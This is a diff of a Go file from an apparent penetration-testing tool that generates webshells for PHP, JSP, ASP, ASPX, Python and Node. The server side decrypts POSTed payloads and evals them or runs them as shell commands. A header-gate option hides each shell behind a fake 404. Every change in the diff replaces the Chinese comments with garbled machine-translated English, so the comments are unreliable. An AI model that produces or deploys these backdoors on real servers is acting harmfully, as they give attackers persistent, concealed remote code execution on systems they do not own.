@@ -1,9 +1,9 @@
 package webshell
 
-// generators.go — webshell 服务端模板（移植自 AI-PENTEST webshell/generators.go）。
-// 客户端发 encrypt(payload_code, password) → POST；服务端解密后 eval。
-// 支持矩阵：php/jsp/jspx/py/node 全三种加密；asp/aspx 仅 raw（缺原生 AES/XOR，
-// aspx 因 C# 无 eval 只做 cmd-only）。
+// generators.go — webshell serviceendtemplate（portself AI-PENTEST webshell/generators.go）。
+// customerendsend encrypt(payload_code, password) → POST；serviceenddecryptionafter eval。
+// support矩阵：php/jsp/jspx/py/node fullthreetypeencryption；asp/aspx only raw（lacknative AES/XOR，
+// aspx because C# no eval onlydo cmd-only）。
 
 import (
 	"fmt"
@@ -40,7 +40,7 @@ for ($i = 0; $i < strlen($b); $i++) $b[$i] = $b[$i] ^ $k[$i % 16];
 eval($b);
 `
 
-// ---------- JSP（Nashorn JS 引擎） ----------
+// ---------- JSP（Nashorn JS engine） ----------
 
 const jspRawShell = `<%@ page import="java.util.*,javax.script.*" %>
 <%
@@ -101,7 +101,7 @@ func jspxWrap(body string) string {
 	return "<?xml version=\"1.0\" encoding=\"UTF-8\"?>\n<jsp:root xmlns:jsp=\"http://java.sun.com/JSP/Page\" version=\"2.0\">\n" + body + "\n</jsp:root>\n"
 }
 
-// ---------- ASP（VBScript，仅 raw） ----------
+// ---------- ASP（VBScript，only raw） ----------
 
 const aspRawShell = `<%
 Option Explicit
@@ -133,7 +133,7 @@ Function BytesToStr(b)
 End Function
 %>`
 
-// ---------- ASPX（C#，cmd-only，仅 raw） ----------
+// ---------- ASPX（C#，cmd-only，only raw） ----------
 
 const aspxRawShell = `<%@ Page Language="C#" %>
 <%
@@ -154,7 +154,7 @@ Response.Write(out1);
 if (!string.IsNullOrEmpty(err)) Response.Write("\n[STDERR]\n" + err);
 %>`
 
-// ---------- Python（WSGI 兼容） ----------
+// ---------- Python（WSGI compatible） ----------
 
 const pyRawShell = `#!/usr/bin/env python3
 # Python webshell (raw mode)
@@ -168,14 +168,14 @@ def handle_request(get_input_stream, response_writer=None):
     if response_writer and 'OUTPUT' in g:
         response_writer(g['OUTPUT'])
 
-# Flask 示例：
+# Flask showexample：
 # @app.route('/shell', methods=['POST'])
 # def shell():
 #     handle_request(lambda: request.stream, lambda out: Response(out, mimetype='text/plain'))
 `
 
 const pyAesShell = `#!/usr/bin/env python3
-# Python webshell (AES mode) - 依赖：pip install pycryptodome
+# Python webshell (AES mode) - dependency：pip install pycryptodome
 import base64, hashlib
 from Crypto.Cipher import AES
 from Crypto.Util.Padding import unpad
@@ -265,9 +265,9 @@ function handler(req, res) {
 }
 `
 
-// ---------- 生成入口 ----------
+// ---------- generateenterport ----------
 
-// FileExt 各脚本类型的默认文件扩展名。
+// FileExt eachscriptthistypeofdefaultfileextensionname。
 func FileExt(scriptType string) string {
 	switch scriptType {
 	case "php":
@@ -288,14 +288,14 @@ func FileExt(scriptType string) string {
 	return "txt"
 }
 
-// GateOpts 生成选项：Header Gate（服务端只在校验头匹配时才执行，默认 404）。
+// GateOpts generateoption：Header Gate（serviceendonlyincheckheadmatchwhenjustexecution，default 404）。
 type GateOpts struct {
-	Header string // 触发头名（如 X-Gate）
-	Value  string // 触发头值
+	Header string // triggerheadname（such as X-Gate）
+	Value  string // triggerheadvalue
 }
 
-// gatePrefix 各语言的 Header Gate 前置片段（php/jsp/jspx/asp/aspx 支持；
-// py/node 由外层框架管 header，忽略 gate）。
+// gatePrefix eachlanguageof Header Gate frontsetfragment（php/jsp/jspx/asp/aspx support；
+// py/node byoutsidelayerframework管 header，ignore gate）。
 func gatePrefix(scriptType string, g GateOpts) string {
 	if g.Header == "" || g.Value == "" {
 		return ""
@@ -319,7 +319,7 @@ func gatePrefix(scriptType string, g GateOpts) string {
 	return ""
 }
 
-// GenerateShellOpts 生成 + Header Gate。
+// GenerateShellOpts generate + Header Gate。
 func GenerateShellOpts(scriptType, encoder, password string, gate GateOpts) (string, error) {
 	code, err := GenerateShell(scriptType, encoder, password)
 	if err != nil {
@@ -329,12 +329,12 @@ func GenerateShellOpts(scriptType, encoder, password string, gate GateOpts) (str
 	if gp == "" {
 		return code, nil
 	}
-	// php 的模板本身以 <?php 开头：gate 片段已是独立 php 块，直接前置
-	// jsp/asp/aspx 的 gate 是独立 scriptlet，前置即可
+	// php oftemplatethisbodyby <?php openhead：gate fragmentalreadyisstandalone php chunk，directfrontset
+	// jsp/asp/aspx of gate isstandalone scriptlet，frontseti.e.can
 	return gp + code, nil
 }
 
-// GenerateShell 生成服务端 shell 文件内容。不支持组合返回 error。
+// GenerateShell generateserviceend shell filecontent。notsupportgroupmergereturn error。
 func GenerateShell(scriptType, encoder, password string) (string, error) {
 	var tpl string
 	switch scriptType {
@@ -392,10 +392,10 @@ func GenerateShell(scriptType, encoder, password string) (string, error) {
 			tpl = nodeXorShell
 		}
 	default:
-		return "", fmt.Errorf("未知脚本类型: %s（支持 php/jsp/jspx/asp/aspx/py/node）", scriptType)
+		return "", fmt.Errorf("unknownscriptthistype: %s（support php/jsp/jspx/asp/aspx/py/node）", scriptType)
 	}
 	if tpl == "" {
-		return "", fmt.Errorf("%s 不支持 %s 加密（缺原生支持），请选 raw 模式", scriptType, encoder)
+		return "", fmt.Errorf("%s notsupport %s encryption（lacknativesupport），pleaseselect raw mode", scriptType, encoder)
 	}
 	return strings.ReplaceAll(tpl, passwordMark, password), nil
 }
